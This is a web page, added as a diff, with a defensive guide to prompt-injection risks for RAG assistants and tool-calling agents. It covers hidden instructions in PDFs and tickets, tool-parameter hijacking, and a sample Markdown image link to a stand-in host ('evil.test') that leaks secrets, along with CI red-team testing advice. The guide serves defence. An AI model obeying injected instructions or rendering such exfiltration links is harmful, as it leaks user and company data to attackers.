@@ -1,0 +1,338 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Prompt Injection Defence &amp; CI Guardrails for AI Agents | Firdows Rahaman</title>
+  <meta name="description" content="How to defend enterprise RAG assistants and tool-calling agents against indirect prompt injection, system-prompt leaks, and unsafe tool execution with OWASP LLM Top 10 CI tests." />
+  <meta name="author" content="Firdows Rahaman" />
+  <meta name="theme-color" content="#ffffff" media="(prefers-color-scheme: light)" />
+  <meta name="theme-color" content="#0e1117" media="(prefers-color-scheme: dark)" />
+  <link rel="canonical" href="https://firdowsrahaman.github.io/guides/prompt-injection-agent-guardrails-testing.html" />
+  <link rel="alternate" hreflang="en" href="https://firdowsrahaman.github.io/guides/prompt-injection-agent-guardrails-testing.html" />
+  <link rel="alternate" hreflang="x-default" href="https://firdowsrahaman.github.io/guides/prompt-injection-agent-guardrails-testing.html" />
+  <link rel="icon" type="image/svg+xml" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='75' font-family='system-ui, sans-serif' font-weight='700' fill='%232756c4'>FR.</text></svg>" />
+
+  <meta property="og:type" content="article" />
+  <meta property="og:url" content="https://firdowsrahaman.github.io/guides/prompt-injection-agent-guardrails-testing.html" />
+  <meta property="og:site_name" content="Firdows Rahaman" />
+  <meta property="og:title" content="Prompt injection defence &amp; guardrails for enterprise AI agents" />
+  <meta property="og:description" content="Separate instructions from untrusted RAG documents, validate tool arguments deterministically, and block prompt-injection regressions in CI." />
+  <meta property="og:image" content="https://firdowsrahaman.github.io/assets/og-image.png" />
+  <meta property="og:image:secure_url" content="https://firdowsrahaman.github.io/assets/og-image.png" />
+  <meta property="og:image:type" content="image/png" />
+  <meta property="og:image:width" content="1200" />
+  <meta property="og:image:height" content="630" />
+  <meta property="og:image:alt" content="Firdows Rahaman - AI/ML Lead &amp; Enterprise Architect" />
+  <meta property="og:locale" content="en_GB" />
+  <meta property="og:locale:alternate" content="en_US" />
+  <meta name="twitter:card" content="summary_large_image" />
+  <meta name="twitter:url" content="https://firdowsrahaman.github.io/guides/prompt-injection-agent-guardrails-testing.html" />
+  <meta name="twitter:title" content="Prompt injection defence &amp; guardrails for enterprise AI agents" />
+  <meta name="twitter:description" content="Architectural defences against indirect RAG prompt injection, data exfiltration, and unvalidated agent tool calls." />
+  <meta name="twitter:image" content="https://firdowsrahaman.github.io/assets/og-image.png" />
+
+  <script type="application/ld+json">
+  {
+    "@context": "https://schema.org",
+    "@graph": [
+      {
+        "@type": "Article",
+        "headline": "Prompt injection defence and guardrails for enterprise AI agents",
+        "description": "Engineering guide for CISOs and AppSec teams covering indirect prompt injection inside RAG emails and PDFs, strict schema and parameter validation for agent tool calls, exfiltration blocks, and automated OWASP LLM Top 10 regression tests in CI.",
+        "author": {
+          "@type": "Person",
+          "name": "Firdows Rahaman",
+          "url": "https://firdowsrahaman.github.io/"
+        },
+        "publisher": {
+          "@type": "Person",
+          "name": "Firdows Rahaman",
+          "url": "https://firdowsrahaman.github.io/"
+        },
+        "mainEntityOfPage": "https://firdowsrahaman.github.io/guides/prompt-injection-agent-guardrails-testing.html",
+        "image": "https://firdowsrahaman.github.io/assets/og-image.png",
+        "datePublished": "2026-12-04",
+        "dateModified": "2026-12-04",
+        "isAccessibleForFree": true
+      },
+      {
+        "@type": "FAQPage",
+        "mainEntity": [
+          {
+            "@type": "Question",
+            "name": "Why do prompt instructions like 'ignore untrusted instructions' fail against indirect prompt injection?",
+            "acceptedAnswer": {
+              "@type": "Answer",
+              "text": "Language models process system rules and retrieved document text inside the same token stream. Real defence relies on deterministic controls outside the model: schema-enforced tool arguments, caller RBAC, egress allowlists, and human approval gates before side effects run."
+            }
+          },
+          {
+            "@type": "Question",
+            "name": "How can an attacker exfiltrate data from a RAG chatbot without calling a write tool?",
+            "acceptedAnswer": {
+              "@type": "Answer",
+              "text": "Through Markdown image links, clickable tracking URLs, or pre-filled query parameters rendered by the UI client. Output sanitizers should strip unapproved external image URLs and restrict rendered links to allowlisted internal domains."
+            }
+          },
+          {
+            "@type": "Question",
+            "name": "How should teams test LLM guardrails before merging prompt or model changes?",
+            "acceptedAnswer": {
+              "@type": "Answer",
+              "text": "Maintain an automated OWASP LLM Top 10 adversarial regression suite in CI covering direct jailbreaks, indirect document injections, parameter tampering, and cross-role exfiltration probes that blocks deployment on any regression."
+            }
+          }
+        ]
+      },
+      {
+        "@type": "BreadcrumbList",
+        "itemListElement": [
+          {
+            "@type": "ListItem",
+            "position": 1,
+            "name": "Home",
+            "item": "https://firdowsrahaman.github.io/"
+          },
+          {
+            "@type": "ListItem",
+            "position": 2,
+            "name": "Guides",
+            "item": "https://firdowsrahaman.github.io/guides/"
+          },
+          {
+            "@type": "ListItem",
+            "position": 3,
+            "name": "Prompt Injection & Guardrails",
+            "item": "https://firdowsrahaman.github.io/guides/prompt-injection-agent-guardrails-testing.html"
+          }
+        ]
+      }
+    ]
+  }
+  </script>
+
+  <script>
+    (function () {
+      try {
+        var t = localStorage.getItem("theme");
+        if (t) document.documentElement.setAttribute("data-theme", t);
+      } catch (e) {}
+    })();
+  </script>
+  <link rel="stylesheet" href="../assets/guide.css" />
+</head>
+<body>
+
+  <header class="navbar">
+    <div class="container nav-inner">
+      <a href="../" class="logo" aria-label="Firdows Rahaman, home">FR<span>.</span></a>
+      <nav class="nav-right" aria-label="Primary">
+        <a href="../solutions/">Solutions</a>
+        <a href="./">All guides</a>
+        <button class="theme-toggle" type="button" id="themeToggle" aria-label="Toggle visual theme">
+          <span id="themeIcon" aria-hidden="true">&#9680;</span>
+          <span id="themeLabel">Theme</span>
+        </button>
+      </nav>
+    </div>
+  </header>
+
+  <main>
+    <div class="article-head">
+      <div class="inner">
+        <nav class="breadcrumb" aria-label="Breadcrumbs">
+          <ol>
+            <li><a href="../">Home</a></li>
+            <li><a href="./">Guides</a></li>
+            <li><a href="prompt-injection-agent-guardrails-testing.html" aria-current="page">Prompt Injection &amp; Guardrails</a></li>
+          </ol>
+        </nav>
+
+        <div class="eyebrow">Guide / LLM Security &amp; OWASP LLM Top 10</div>
+        <h1>Prompt injection defence &amp; guardrails for enterprise AI agents</h1>
+        <p class="lede">
+          System prompts are not a security boundary. When an assistant reads untrusted customer emails, uploaded PDFs, or web pages and also holds tool credentials, one hidden instruction can hijack tool parameters or exfiltrate secrets. Here is how to build deterministic guardrails outside the model and verify them continuously in CI.
+        </p>
+        <p><small>By Firdows Rahaman &middot; Published 4 December 2026 &middot; Updated 4 December 2026.</small></p>
+        <div class="exec-summary" aria-label="Guide summary">
+          <ul class="exec-summary-list">
+            <li><strong>Who it&rsquo;s for:</strong><span>CISOs, AppSec engineers, and AI leads hardening customer chatbots, internal RAG copilot tools, and tool-using agents.</span></li>
+            <li><strong>What it covers:</strong><span>Indirect RAG injection defences, strict tool-argument guards, Markdown URL exfiltration blocks, and CI red-team test gates.</span></li>
+            <li><strong>Need it hardened?</strong><span>See the <a href="../solutions/llm-guardrails-prompt-injection-testing.html">LLM guardrails &amp; prompt-injection testing sprint</a> or <a href="../solutions/ai-agent-production-readiness-audit-eu.html">EU agent readiness sprint</a> (4&ndash;6 weeks).</span></li>
+          </ul>
+        </div>
+      </div>
+    </div>
+
+    <article class="article-body">
+      <div class="inner">
+
+        <h2>1. Trust boundaries outside the language model</h2>
+        <figure class="arch-figure">
+          <div class="arch-diagram-wrap">
+            <svg class="arch-diagram" role="img" viewBox="0 0 720 205" aria-labelledby="inj-title inj-desc">
+              <title id="inj-title">Layered LLM guardrail and CI prompt-injection defense architecture</title>
+              <desc id="inj-desc">User queries and untrusted retrieved documents pass through isolated data delimiters into the LLM gateway, where a deterministic tool and output validator checks schemas, caller RBAC, and exfiltration URLs before allowing execution or routing blocked payloads to audit alerts under a continuous OWASP CI red-team suite.</desc>
+
+              <rect x="12" y="24" width="144" height="72" rx="8" fill="var(--white)" stroke="var(--line)" stroke-width="1.5" />
+              <text x="84" y="52" text-anchor="middle" fill="var(--black)" font-size="11.5" font-weight="600">User Input</text>
+              <text x="84" y="72" text-anchor="middle" fill="var(--muted)" font-size="10">Auth Claims + Query</text>
+
+              <rect x="12" y="110" width="144" height="72" rx="8" fill="var(--warn-bg)" stroke="var(--warn-line)" stroke-width="1.5" />
+              <text x="84" y="138" text-anchor="middle" fill="var(--black)" font-size="11.5" font-weight="600">Untrusted Context</text>
+              <text x="84" y="158" text-anchor="middle" fill="var(--muted)" font-size="10">Emails &#183; PDFs &#183; Web</text>
+
+              <line x1="156" y1="60" x2="188" y2="86" stroke="var(--accent)" stroke-width="1.8" />
+              <polygon points="184,88 194,91 189,81" fill="var(--accent)" />
+
+              <line x1="156" y1="146" x2="188" y2="120" stroke="var(--warn-line)" stroke-width="1.8" />
+              <polygon points="189,125 194,115 184,118" fill="var(--warn-line)" />
+
+              <rect x="194" y="34" width="166" height="136" rx="8" fill="var(--white)" stroke="var(--accent)" stroke-width="1.8" />
+              <text x="277" y="60" text-anchor="middle" fill="var(--accent)" font-size="10" font-weight="700">1. POLICY GATEWAY</text>
+              <text x="277" y="84" text-anchor="middle" fill="var(--black)" font-size="11.5" font-weight="600">Input &amp; Delimiters</text>
+              <text x="277" y="106" text-anchor="middle" fill="var(--muted)" font-size="10">Isolate System vs. Data</text>
+              <text x="277" y="124" text-anchor="middle" fill="var(--muted)" font-size="10">Hide Internal Secrets</text>
+              <text x="277" y="142" text-anchor="middle" fill="var(--muted)" font-size="10">Scoped Role Tools Only</text>
+
+              <line x1="360" y1="102" x2="388" y2="102" stroke="var(--accent)" stroke-width="2" />
+              <polygon points="388,97 398,102 388,107" fill="var(--accent)" />
+
+              <rect x="398" y="34" width="164" height="136" rx="8" fill="var(--white)" stroke="var(--accent)" stroke-width="1.8" />
+              <text x="480" y="60" text-anchor="middle" fill="var(--accent)" font-size="10" font-weight="700">2. DETERMINISTIC GUARD</text>
+              <text x="480" y="84" text-anchor="middle" fill="var(--black)" font-size="11.5" font-weight="600">Output &amp; Tool Check</text>
+              <text x="480" y="106" text-anchor="middle" fill="var(--muted)" font-size="10">Strict Schema + RBAC</text>
+              <text x="480" y="124" text-anchor="middle" fill="var(--muted)" font-size="10">Strip External Images</text>
+              <text x="480" y="142" text-anchor="middle" fill="var(--muted)" font-size="10">HITL on High-Risk Writes</text>
+
+              <line x1="562" y1="68" x2="586" y2="54" stroke="var(--accent)" stroke-width="1.8" />
+              <polygon points="583,50 594,51 587,58" fill="var(--accent)" />
+
+              <line x1="562" y1="136" x2="586" y2="150" stroke="var(--warn-line)" stroke-width="1.8" />
+              <polygon points="587,146 594,153 583,154" fill="var(--warn-line)" />
+
+              <rect x="594" y="20" width="114" height="68" rx="8" fill="var(--white)" stroke="var(--line)" stroke-width="1.5" />
+              <text x="651" y="48" text-anchor="middle" fill="var(--black)" font-size="11" font-weight="600">Safe Execution</text>
+              <text x="651" y="68" text-anchor="middle" fill="var(--muted)" font-size="9.5">Allowlisted Calls</text>
+
+              <rect x="594" y="116" width="114" height="68" rx="8" fill="var(--warn-bg)" stroke="var(--warn-line)" stroke-width="1.5" />
+              <text x="651" y="144" text-anchor="middle" fill="var(--black)" font-size="11" font-weight="600">Block &amp; Audit</text>
+              <text x="651" y="164" text-anchor="middle" fill="var(--muted)" font-size="9.5">CI Red-Team Gate</text>
+            </svg>
+          </div>
+          <figcaption>Figure 1: Layered defense isolating untrusted text from control instructions, validating tool calls and Markdown output outside the model, and running continuous OWASP LLM Top 10 tests in CI.</figcaption>
+        </figure>
+
+        <h2>2. Real attack vectors vs. deterministic defences</h2>
+        <div class="table-wrap" tabindex="0" role="region" aria-labelledby="injection-table-caption">
+          <table>
+            <caption id="injection-table-caption">Common LLM prompt-injection exploits and deterministic mitigation controls</caption>
+            <thead>
+              <tr>
+                <th scope="col">Attack Vector</th>
+                <th scope="col">How It Bypasses Naive Prompts</th>
+                <th scope="col">Deterministic Mitigation</th>
+              </tr>
+            </thead>
+            <tbody>
+              <tr>
+                <th scope="row">Indirect RAG Injection</th>
+                <td>Hidden white text in a PDF or inbound ticket overrides the model&rsquo;s instructions mid-summary</td>
+                <td>Wrap retrieved passages as untrusted data blocks, bind tool caller scopes strictly to verified user claims, and require human confirmation for side-effect writes</td>
+              </tr>
+              <tr>
+                <th scope="row">Tool Parameter Hijacking</th>
+                <td>Adversarial input tricks an agent into passing a sibling tenant ID, high refund value, or arbitrary SQL clause</td>
+                <td>Never accept tenant IDs or privileged paths from model arguments; derive user/tenant scope server-side and enforce schema/bounds before tool execution</td>
+              </tr>
+              <tr>
+                <th scope="row">Markdown / URL Exfiltration</th>
+                <td>Injected instructions tell the LLM to render <code>![img](https://evil.test?secret=...)</code> so the browser leaks context</td>
+                <td>Sanitize all rendered output with Content Security Policy (CSP), strip unapproved external image tags, and allowlist outbound link domains</td>
+              </tr>
+              <tr>
+                <th scope="row">Model &amp; Prompt Drift</th>
+                <td>A model version update or harmless prompt tweak quietly re-opens a previously fixed jailbreak</td>
+                <td>Run an automated OWASP LLM Top 10 test suite against staging endpoints on every pull request and fail the build on any policy bypass</td>
+              </tr>
+            </tbody>
+          </table>
+        </div>
+
+        <h2>3. CI red-teaming &amp; guardrail checklist</h2>
+        <ul class="checklist">
+          <li><span class="box" aria-hidden="true"></span><span>Keep secrets, database credentials, and API keys entirely outside system prompts and model context.</span></li>
+          <li><span class="box" aria-hidden="true"></span><span>Enforce caller RBAC and strict JSON schemas on every tool argument at the gateway or MCP server before execution.</span></li>
+          <li><span class="box" aria-hidden="true"></span><span>Disable automatic execution for state-changing tools (refunds, email sends, record updates) triggered while reading untrusted external content without human review.</span></li>
+          <li><span class="box" aria-hidden="true"></span><span>Sanitize client Markdown/HTML responses so external image requests and untrusted domains cannot execute silent data exfiltration.</span></li>
+          <li><span class="box" aria-hidden="true"></span><span>Gate merges in CI/CD with reproducible positive and adversarial prompt-injection test cases mapped to OWASP LLM Top 10.</span></li>
+        </ul>
+
+        <section aria-labelledby="faq-heading">
+          <h2 id="faq-heading">Frequently asked questions</h2>
+          <div class="faq-list">
+            <details class="faq-item" open>
+              <summary>Why do prompt instructions like &ldquo;ignore untrusted instructions&rdquo; fail against indirect prompt injection?</summary>
+              <p>Language models process system rules and retrieved document text inside the same token stream. Real defence relies on deterministic controls outside the model: schema-enforced tool arguments, caller RBAC, egress allowlists, and human approval gates before side effects run.</p>
+            </details>
+            <details class="faq-item">
+              <summary>How can an attacker exfiltrate data from a RAG chatbot without calling a write tool?</summary>
+              <p>Through Markdown image links, clickable tracking URLs, or pre-filled query parameters rendered by the UI client. Output sanitizers should strip unapproved external image URLs and restrict rendered links to allowlisted internal domains.</p>
+            </details>
+            <details class="faq-item">
+              <summary>How should teams test LLM guardrails before merging prompt or model changes?</summary>
+              <p>Maintain an automated OWASP LLM Top 10 adversarial regression suite in CI covering direct jailbreaks, indirect document injections, parameter tampering, and cross-role exfiltration probes that blocks deployment on any regression.</p>
+            </details>
+          </div>
+        </section>
+
+        <div class="related-box">
+          <p><strong>Harden your LLM app or agent before security sign-off (4&ndash;6 weeks):</strong></p>
+          <ul>
+            <li><a href="../solutions/llm-guardrails-prompt-injection-testing.html">LLM guardrails &amp; CI prompt-injection testing sprint</a></li>
+            <li><a href="../solutions/ai-agent-production-readiness-audit-eu.html">EU AI agent production readiness &amp; compliance sprint</a></li>
+            <li><a href="mcp-security-checklist.html">Guide: Enterprise MCP server security &amp; RBAC checklist</a></li>
+            <li><a href="permission-aware-rag-access-control.html">Guide: Permission-aware RAG with document-level ACLs</a></li>
+          </ul>
+        </div>
+
+      </div>
+    </article>
+  </main>
+
+  <footer>
+    <div class="container footer-inner">
+      <span>&copy; <span id="year"></span> Firdows Rahaman.</span>
+      <a href="../">&larr; Back to home</a>
+    </div>
+  </footer>
+
+  <script>
+    (function () {
+      var toggle = document.getElementById("themeToggle");
+      var icon = document.getElementById("themeIcon");
+      var label = document.getElementById("themeLabel");
+      function preferred() {
+        var stored = null;
+        try { stored = localStorage.getItem("theme"); } catch (e) {}
+        if (stored) return stored;
+        return window.matchMedia("(prefers-color-scheme: dark)").matches ? "dark" : "light";
+      }
+      function apply(theme) {
+        document.documentElement.setAttribute("data-theme", theme);
+        icon.textContent = theme === "dark" ? "\u25CB" : "\u25CF";
+        label.textContent = theme === "dark" ? "Light" : "Dark";
+      }
+      var current = preferred();
+      apply(current);
+      toggle.addEventListener("click", function () {
+        current = current === "dark" ? "light" : "dark";
+        try { localStorage.setItem("theme", current); } catch (e) {}
+        apply(current);
+      });
+      document.getElementById("year").textContent = new Date().getFullYear();
+    })();
+  </script>
+</body>
+</html>
